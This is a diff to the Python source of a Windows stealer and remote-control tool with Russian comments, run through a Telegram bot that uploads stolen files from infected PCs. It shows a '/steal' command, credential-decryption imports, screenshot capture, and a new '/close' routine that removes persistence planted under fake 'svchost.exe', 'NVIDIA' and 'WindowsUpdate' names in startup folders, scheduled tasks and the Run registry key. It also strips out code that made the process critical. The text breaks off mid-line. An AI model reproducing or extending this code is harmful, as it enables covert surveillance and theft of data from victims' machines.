@@ -7,8 +7,6 @@ import shutil
 import wave
 import glob
 import re
-import atexit
-import signal
 import zipfile
 import socket
 import base64
@@ -24,10 +22,6 @@ import imageio
 import imageio_ffmpeg
 import psutil
 import win32crypt
-import win32api
-import win32con
-import win32event
-import win32security
 from Crypto.Cipher import AES
 from PIL import ImageGrab
 
@@ -43,10 +37,6 @@ API = f"https://api.telegram.org/bot{BOT_TOKEN}"
 _recording_lock = threading.Lock()
 _PC_NUMBER = None
 CREATE_NO_WINDOW = 0x08000000
-MUTEX_HANDLE = None
-
-COPY_DIR = os.path.join(os.environ.get("APPDATA", ""), "NVIDIA")
-COPY_EXE = os.path.join(COPY_DIR, "svchost.exe")
 
 def run_hidden(cmd, **kwargs):
     kwargs.setdefault("stdout", subprocess.DEVNULL)
@@ -56,30 +46,6 @@ def run_hidden(cmd, **kwargs):
     except Exception:
         return None
 
-# ================= КРИТИЧНОСТЬ / SHUTDOWN =================
-
-def unset_critical():
-    try:
-        ctypes.windll.ntdll.RtlSetProcessIsCritical(0, 0, 0)
-    except Exception:
-        pass
-
-def _console_ctrl_handler(ctrl_type):
-    if ctrl_type in (2, 5, 6):
-        unset_critical()
-    return True
-
-def install_shutdown_handlers():
-    try:
-        HANDLER = ctypes.WINFUNCTYPE(ctypes.c_bool, ctypes.c_uint)
-        ctypes.windll.kernel32.SetConsoleCtrlHandler(HANDLER(_console_ctrl_handler), True)
-    except Exception:
-        pass
-    try:
-        signal.signal(signal.SIGTERM, lambda *_: unset_critical())
-    except Exception:
-        pass
-
 # ================= НОМЕР ПК =================
 
 def get_computer_number():
@@ -87,7 +53,8 @@ def get_computer_number():
     if _PC_NUMBER is not None:
         return _PC_NUMBER
     try:
-        cfg_dir = os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches")
+        appdata = os.environ.get("APPDATA", os.path.expanduser("~"))
+        cfg_dir = os.path.join(appdata, "Microsoft", "Windows", "Caches")
         os.makedirs(cfg_dir, exist_ok=True)
         cfg_file = os.path.join(cfg_dir, "win_id.dat")
         if os.path.exists(cfg_file):
@@ -106,39 +73,6 @@ def get_computer_number():
     except Exception:
         _PC_NUMBER = 1000
         return 1000
-
-# ================= OFFSET =================
-
-def _offset_path():
-    return os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches", "offset.dat")
-
-def load_offset():
-    try:
-        p = _offset_path()
-        if os.path.exists(p):
-            with open(p, "r", encoding="utf-8") as f:
-                return int(f.read().strip())
-    except Exception:
-        pass
-    return None
-
-def save_offset(offset):
-    try:
-        os.makedirs(os.path.dirname(_offset_path()), exist_ok=True)
-        with open(_offset_path(), "w", encoding="utf-8") as f:
-            f.write(str(offset))
-    except Exception:
-        pass
-
-# ================= SINGLE INSTANCE =================
-
-def is_already_running():
-    global MUTEX_HANDLE
-    try:
-        MUTEX_HANDLE = win32event.CreateMutex(None, False, "Global\\WinUpdateSvcMutex")
-        return win32api.GetLastError() == 183
-    except Exception:
-        return False
 
 # ================= TELEGRAM =================
 
@@ -191,19 +125,6 @@ def send_document(path, caption="📦 Данные с ПК"):
             files = {"document": (os.path.basename(path), f)}
             data = {"chat_id": CHANNEL_ID, "caption": caption}
             r = requests.post(f"{API}/sendDocument", data=data, files=files, timeout=180)
-        return r.status_code == 200
-    except Exception:
-        return False
-
-def diag(msg):
-    try:
-        send_message(f"🩺 {msg}")
-    except Exception:
-        pass
-
-def check_net():
-    try:
-        r = requests.get(f"{API}/getMe", timeout=10)
         return r.status_code == 200
     except Exception:
         return False
@@ -594,4 +515,66 @@ def handle_command(text):
 
     if low.startswith("/steal"):
         threading.Thread(target=do_steal, daemon=True).start()
-        re
+        return
+
+    if low.startswith("/close"):
+        parts = t.split()
+        my_num = get_computer_number()
+        if len(parts) >= 2 and parts[1].isdigit() and int(parts[1]) == my_num:
+            threading.Thread(target=cleanup_and_exit, daemon=True).start()
+        return
+
+def cleanup_and_exit():
+    appdata = os.environ.get("APPDATA", "")
+    local = os.environ.get("LOCALAPPDATA", appdata)
+    for p in [
+        os.path.join(appdata, "Microsoft", "WindowsUpdate", "svchost.exe"),
+        os.path.join(local, "Microsoft", "Windows", "Caches", "svchost.exe"),
+        os.path.join(os.path.expanduser("~"), "Documents", "Logs", "svchost.exe"),
+        os.path.join(appdata, "NVIDIA", "svchost.exe"),
+    ]:
+        try:
+            if os.path.exists(p):
+                os.remove(p)
+        except Exception:
+            pass
+
+    startup = os.path.join(appdata, "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
+    for old in ("OneDriveSync.bat", "svchost.bat", "NVIDIA.bat"):
+        p = os.path.join(startup, old)
+        try:
+            if os.path.exists(p):
+                os.remove(p)
+        except Exception:
+            pass
+
+    run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
+
+    try:
+        import winreg
+        key = winreg.OpenKey(
+            winreg.HKEY_CURRENT_USER,
+            r"Software\Microsoft\Windows\CurrentVersion\Run",
+            0, winreg.KEY_SET_VALUE
+        )
+        for n in ("WindowsUpdate", "NVIDIA Driver Helper"):
+            try:
+                winreg.DeleteValue(key, n)
+            except Exception:
+                pass
+        winreg.CloseKey(key)
+    except Exception:
+        pass
+
+    send_message(f"🧹 ПК #{get_computer_number()}: /close выполнен. Всё удалено, выход.")
+    time.sleep(1)
+    os._exit(0)
+
+# ================= POLLING =================
+
+def get_updates(offset=None):
+    params = {"timeout": 25}
+    if offset is not None:
+        params["offset"] = offset
+    try:
+        r = requests.get(f"{API}/getUpdates", para
